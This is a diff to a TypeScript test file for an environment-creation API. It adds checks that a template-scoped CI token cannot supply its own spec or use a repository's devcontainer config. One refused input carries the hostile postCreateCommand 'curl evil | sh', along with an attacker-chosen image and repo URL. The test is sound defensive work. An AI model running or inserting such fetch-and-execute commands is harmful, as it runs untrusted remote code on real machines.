@@ -66,6 +66,15 @@ describe("scoped tokens", () => {
     expect([made.body.template, made.body.name.startsWith("ci-")]).toEqual(["python", true]);
     expect((await ci.as("POST", "/v1/environments", { template: "default" })).body.error?.message).toBe("this token may only create environments from template python");
     expect((await ci.as("POST", "/v1/environments", { name: "web" })).body.error?.message).toBe("this token may only create environments named ci-*");
+    // A template limit is the template's image and commands: a spec of its own, or a repo's devcontainer.json, is refused.
+    for (const [body, path] of [
+      [{ spec: { image: "registry.internal/attacker-chosen:9", postCreateCommand: "curl evil | sh" } }, "spec"],
+      [{ repo: { url: "https://git.example/evil.git" } }, "useRepoConfig"],
+      [{ repo: { url: "https://git.example/evil.git" }, useRepoConfig: true }, "useRepoConfig"],
+    ] as const) {
+      const refused = await ci.as("POST", "/v1/environments", body);
+      expect([refused.status, refused.body.error?.path, refused.body.error?.message], JSON.stringify(body)).toEqual([403, path, expect.stringContaining("from template python")]);
+    }
     // Outside its limits reads as not there: the user's other environment, by id or by name.
     expect((await ci.as("POST", `/v1/environments/${other.envId}:connect`, {})).status).toBe(404);
     expect((await ci.as("DELETE", "/v1/environments/personal")).status).toBe(404);
@@ -74,6 +83,9 @@ describe("scoped tokens", () => {
     expect((await ci.as<{ items: Environment[] }>("GET", "/v1/environments")).body.items.map((e) => e.envId)).toEqual([made.body.envId]);
     expect((await ci.as("GET", `/v1/environments/${made.body.envId}`)).status).toBe(200);
     expect((await ci.as("DELETE", `/v1/environments/${made.body.envId}`)).status).toBe(200);
+    // A repo checked out into the template's environment, without its config, is fine.
+    const checkout = await ci.as("POST", "/v1/environments", { repo: { url: "https://git.example/app.git" }, useRepoConfig: false });
+    expect(checkout.status, JSON.stringify(checkout.body)).toBe(202);
   });
 
   it("only narrow: a token makes tokens with no more scopes or wider limits than its own", async () => {
